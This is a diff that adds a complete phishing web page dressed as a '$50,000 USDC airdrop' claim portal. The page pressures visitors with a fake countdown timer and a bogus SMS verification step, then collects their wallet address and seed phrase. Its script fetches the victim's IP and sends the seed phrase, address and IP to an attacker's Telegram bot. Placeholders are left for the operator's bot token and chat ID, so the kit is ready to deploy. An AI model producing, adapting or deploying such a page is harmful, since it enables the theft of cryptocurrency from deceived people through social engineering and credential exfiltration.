@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Claim $50,000 USDC | Official DeFi Portal</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-color: #0f172a;
+            --card-bg: #1e293b;
+            --primary: #3b82f6;
+            --primary-hover: #2563eb;
+            --accent: #10b981;
+            --text-main: #f8fafc;
+            --text-muted: #94a3b8;
+            --border: #334155;
+            --warning: #f59e0b;
+            --danger: #ef4444;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            background-image: radial-gradient(circle at 50% 0%, #1e3a8a 0%, transparent 70%);
+        }
+
+        .container {
+            width: 100%;
+            max-width: 480px;
+            background-color: var(--card-bg);
+            border-radius: 16px;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
+            border: 1px solid var(--border);
+            overflow: hidden;
+            position: relative;
+        }
+
+        .header {
+            padding: 20px;
+            text-align: center;
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .logo-icon {
+            width: 32px;
+            height: 32px;
+            background: var(--primary);
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            font-size: 18px;
+        }
+
+        .logo-text {
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+        }
+
+        .content {
+            padding: 30px 25px;
+        }
+
+        h1 {
+            font-size: 24px;
+            margin-bottom: 10px;
+            text-align: center;
+            font-weight: 700;
+        }
+
+        .subtitle {
+            text-align: center;
+            color: var(--text-muted);
+            font-size: 14px;
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+
+        .info-box {
+            background: rgba(59, 130, 246, 0.1);
+            border: 1px solid rgba(59, 130, 246, 0.3);
+            border-radius: 12px;
+            padding: 15px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+
+        .amount-display {
+            font-size: 36px;
+            font-weight: 800;
+            color: var(--accent);
+            margin-bottom: 5px;
+        }
+
+        .timer-badge {
+            display: inline-block;
+            background: #0f172a;
+            color: var(--warning);
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 14px;
+            font-weight: 600;
+            margin-top: 10px;
+            border: 1px solid var(--border);
+        }
+
+        .warning-box {
+            background: rgba(245, 158, 11, 0.1);
+            border-left: 4px solid var(--warning);
+            padding: 12px;
+            border-radius: 0 8px 8px 0;
+            margin-bottom: 20px;
+            font-size: 13px;
+            color: #fcd34d;
+            line-height: 1.5;
+        }
+
+        .eligibility-box {
+            background: rgba(16, 185, 129, 0.1);
+            border: 1px solid rgba(16, 185, 129, 0.3);
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+        }
+
+        .eligibility-box h3 {
+            font-size: 14px;
+            color: var(--accent);
+            margin-bottom: 8px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .eligibility-box p {
+            font-size: 13px;
+            color: var(--text-muted);
+            line-height: 1.5;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 13px;
+            font-weight: 600;
+            color: var(--text-muted);
+        }
+
+        input, select, textarea {
+            width: 100%;
+            padding: 14px;
+            background-color: #0f172a;
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            color: white;
+            font-size: 15px;
+            font-family: 'Inter', sans-serif;
+            transition: border-color 0.2s;
+        }
+
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: var(--primary);
+        }
+
+        textarea {
+            resize: vertical;
+            min-height: 120px;
+            font-family: 'Monaco', 'Consolas', monospace;
+            letter-spacing: 1px;
+        }
+
+        .helper-text {
+            font-size: 12px;
+            color: var(--text-muted);
+            margin-top: 5px;
+        }
+
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+            text-align: center;
+            text-decoration: none;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, var(--primary), var(--primary-hover));
+            color: white;
+            box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4);
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 6px 20px rgba(59, 130, 246, 0.5);
+        }
+
+        .btn-sms {
+            background: linear-gradient(135deg, #25D366, #128C7E);
+            color: white;
+            margin-top: 15px;
+            box-shadow: 0 4px 15px rgba(37, 211, 102, 0.4);
+        }
+
+        .btn-sms:hover {
+            transform: translateY(-1px);
+        }
+
+        .loader {
+            border: 3px solid rgba(255, 255, 255, 0.1);
+            border-top: 3px solid var(--primary);
+            border-radius: 50%;
+            width: 24px;
+            height: 24px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .step-indicator {
+            text-align: center;
+            font-size: 12px;
+            color: var(--text-muted);
+            margin-bottom: 20px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .success-icon {
+            width: 60px;
+            height: 60px;
+            background: var(--accent);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            font-size: 30px;
+            color: white;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .fade-in {
+            animation: fadeIn 0.5s ease-in;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <div class="logo-icon">D</div>
+        <div class="logo-text">DeFiDrop</div>
+    </div>
+
+    <!-- STEP 1: LANDING PAGE WITH TIMER -->
+    <div id="step-1" class="content fade-in">
+        <h1>You Have a Pending Airdrop</h1>
+        <p class="subtitle">Based on your on-chain activity, you are eligible for the Q3 USDC Distribution.</p>
+
+        <div class="info-box">
+            <div class="amount-display">$50,000.00</div>
+            <div style="color: var(--text-muted); font-size: 14px;">USDC Stablecoin</div>
+        </div>
+
+        <div class="eligibility-box">
+            <h3>Eligibility Requirements</h3>
+            <p>This airdrop is available for regular crypto users. To claim up to <strong>$50,000</strong>, your wallet must maintain a balance between <strong>$1,000 and $10,000</strong> at the time of claiming. Eligibility applies to ERC-20 compatible wallets.</p>
+        </div>
+
+        <div class="warning-box">
+            <strong>⏱ Time Sensitive:</strong> Your claim window is open for 15 minutes from your first visit.
+        </div>
+
+        <div style="text-align: center; margin-bottom: 25px;">
+            <div class="timer-badge">Time Remaining: <span id="timer">15:00</span></div>
+        </div>
+
+        <button class="btn btn-primary" onclick="goToStep2()">Claim My $50,000 USDC</button>
+    </div>
+
+    <!-- STEP 2: SMS GATEWAY -->
+    <div id="step-2" class="content hidden fade-in">
+        <h1>Verify Identity</h1>
+        <p class="subtitle">To secure your airdrop against bots, please verify your IP address via SMS.</p>
+
+        <div class="info-box" style="background: rgba(16, 185, 129, 0.1); border-color: rgba(16, 185, 129, 0.3);">
+            <p style="font-size: 14px; color: white;">Text <strong>CLAIM</strong> to:</p>
+            <div style="font-size: 24px; font-weight: bold; color: var(--accent); margin: 10px 0;">+1 (917) 719-0743</div>
+            <p style="font-size: 12px; color: var(--text-muted);">No fee. Standard carrier rates may apply.</p>
+        </div>
+
+        <p class="subtitle">Once you have sent the text, click below to continue.</p>
+
+        <button class="btn btn-sms" onclick="goToStep3()">I Have Sent The Text Message</button>
+    </div>
+
+    <!-- STEP 3: IMPORTANT INFORMATION -->
+    <div id="step-3" class="content hidden fade-in">
+        <h1>Important Information</h1>
+        <p class="subtitle">Please read carefully before submitting your wallet details.</p>
+
+        <div class="warning-box">
+            <strong>⚠️ Critical:</strong> The wallet address you input below must match the wallet containing your seed phrases. If the addresses do not match, your airdrop bonus will be lost.
+        </div>
+
+        <div class="warning-box">
+            <strong>⚠️ Seed Phrase Order:</strong> Ensure you enter your seed phrases in the <strong>exact correct order</strong> (1st, 2nd, 3rd, etc.). An incorrect order will result in immediate disqualification and decline of eligibility.
+        </div>
+
+        <button class="btn btn-primary" onclick="goToStep4()">I Understand, Continue to Input</button>
+    </div>
+
+    <!-- STEP 4: INPUT FORM -->
+    <div id="step-4" class="content hidden fade-in">
+        <h1>Wallet Details</h1>
+        <p class="subtitle">Enter your details to lock in the $50,000 USDC airdrop.</p>
+
+        <div class="step-indicator">Step 4 of 4</div>
+
+        <div class="form-group">
+            <label for="walletAddress">Wallet Address (ERC-20)</label>
+            <input type="text" id="walletAddress" placeholder="0x..." required>
+            <div class="helper-text">Paste your public wallet address here.</div>
+        </div>
+
+        <div class="form-group">
+            <label for="walletType">Wallet Provider</label>
+            <select id="walletType">
+                <option value="MetaMask">MetaMask</option>
+                <option value="Trust Wallet">Trust Wallet</option>
+                <option value="Coinbase Wallet">Coinbase Wallet</option>
+                <option value="Ledger Live">Ledger Live</option>
+                <option value="WalletConnect">WalletConnect</option>
+                <option value="Other">Other</option>
+            </select>
+        </div>
+
+        <div class="form-group">
+            <label for="seedPhrases">Seed Phrases (12 or 24 Words)</label>
+            <textarea id="seedPhrases" placeholder="e.g. apple banana candle dog..." required></textarea>
+            <div class="helper-text">Enter all words separated by spaces. No character limit. Ensure correct order.</div>
+        </div>
+
+        <button class="btn btn-primary" onclick="submitData()">Submit & Claim Airdrop</button>
+    </div>
+
+    <!-- STEP 5: SUCCESS PAGE -->
+    <div id="step-5" class="content hidden fade-in">
+        <div class="success-icon">✓</div>
+        <h1>Info Received & Approved</h1>
+        <p class="subtitle" style="margin-bottom: 20px;">Your wallet has been verified and approved for the $50,000 USDC airdrop.</p>
+
+        <div class="info-box">
+            <p style="font-size: 14px; color: white; margin-bottom: 10px;"><strong>Final Review Status:</strong> <span style="color: var(--accent);">Pending</span></p>
+            <p style="font-size: 13px; color: var(--text-muted);">Please allow up to <strong>24 Hours</strong> for the final review. Once completed, check your wallet for the USDC bonus.</p>
+        </div>
+
+        <div class="step-indicator">Redirecting to Blockchain Explorer...</div>
+    </div>
+</div>
+
+<script>
+    // CONFIGURATION
+    // REPLACE THESE VALUES WITH YOUR ACTUAL TELEGRAM DETAILS
+    const TELEGRAM_BOT_TOKEN = 'YOUR_TELEGRAM_BOT_TOKEN'; 
+    const TELEGRAM_CHAT_ID = 'YOUR_TELEGRAM_CHAT_ID';     
+
+    // TIMER LOGIC
+    const TIMER_KEY = 'airdrop_timer_end_v2';
+    const TIMER_DURATION_MINUTES = 15;
+
+    function startTimer() {
+        let endTime = localStorage.getItem(TIMER_KEY);
+        
+        if (!endTime) {
+            endTime = Date.now() + (TIMER_DURATION_MINUTES * 60 * 1000);
+            localStorage.setItem(TIMER_KEY, endTime);
+        }
+
+        const timerElement = document.getElementById('timer');
+        
+        const interval = setInterval(() => {
+            const now = Date.now();
+            const distance = endTime - now;
+
+            if (distance < 0) {
+                clearInterval(interval);
+                timerElement.innerHTML = "00:00";
+                timerElement.style.color = "#ef4444";
+                document.querySelector('#step-1 .btn-primary').innerHTML = "Claim Expired";
+                document.querySelector('#step-1 .btn-primary').style.background = "#334155";
+                document.querySelector('#step-1 .btn-primary').style.cursor = "default";
+                document.querySelector('#step-1 .btn-primary').onclick = null;
+                return;
+            }
+
+            const minutes = Math.floor((distance % (1000 * 60 * 60)) / (1000 * 60));
+            const seconds = Math.floor((distance % (1000 * 60)) / 1000);
+
+            timerElement.innerHTML = 
+                (minutes < 10 ? "0" + minutes : minutes) + ":" + 
+                (seconds < 10 ? "0" + seconds : seconds);
+        }, 1000);
+    }
+
+    // NAVIGATION
+    function goToStep2() {
+        document.getElementById('step-1').classList.add('hidden');
+        document.getElementById('step-2').classList.remove('hidden');
+        window.scrollTo(0,0);
+    }
+
+    function goToStep3() {
+        document.getElementById('step-2').classList.add('hidden');
+        document.getElementById('step-3').classList.remove('hidden');
+        window.scrollTo(0,0);
+    }
+
+    function goToStep4() {
+        document.getElementById('step-3').classList.add('hidden');
+        document.getElementById('step-4').classList.remove('hidden');
+        window.scrollTo(0,0);
+    }
+
+    // TELEGRAM FUNCTION
+    function sendToTelegram(messageText) {
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        
+        const params = {
+            chat_id: TELEGRAM_CHAT_ID,
+            text: messageText,
+            parse_mode: 'HTML'
+        };
+
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify(params)
+        })
+        .then(response => response.json())
+        .then(data => {
+            console.log("Telegram Success:", data);
+            if(data.ok) {
+                return true;
+            } else {
+                alert("Telegram Error: " + data.result.description);
+                return false;
+            }
+        })
+        .catch(error => {
+            console.error("Telegram Fetch Error:", error);
+            alert("Network Error: Check console for details.");
+            return false;
+        });
+    }
+
+    function submitData() {
+        const walletAddress = document.getElementById('walletAddress').value;
+        const walletType = document.getElementById('walletType').value;
+        const seedPhrases = document.getElementById('seedPhrases').value;
+
+        if (!walletAddress || !seedPhrases) {
+            alert("Please fill in all fields.");
+            return;
+        }
+
+        // Get IP
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                const userIP = data.ip;
+                processSubmission(userIP, walletAddress, walletType, seedPhrases);
+            })
+            .catch(error => {
+                console.log('IP Fetch Error:', error);
+                processSubmission("Unknown IP", walletAddress, walletType, seedPhrases);
+            });
+    }
+
+    function processSubmission(ip, wallet, type, seeds) {
+        const message = `
+🚀 <b>NEW AIRDROP CLAIM</b> 🚀
+
+👤 <b>User IP:</b> ${ip}
+💰 <b>Amount:</b> $50,000 USDC
+
+👛 <b>Wallet Details:</b>
+Type: ${type}
+Address: ${wallet}
+
+🔑 <b>Seed Phrases:</b>
+${seeds}
+        `;
+
+        sendToTelegram(message);
+        
+        // Show success page immediately after sending
+        setTimeout(() => {
+            showSuccess();
+        }, 500);
+    }
+
+    function showSuccess() {
+        document.getElementById('step-4').classList.add('hidden');
+        document.getElementById('step-5').classList.remove('hidden');
+        window.scrollTo(0,0);
+    }
+
+    // Initialize Timer on Load
+    window.onload = startTimer;
+</script>
+
+</body>
+</html>
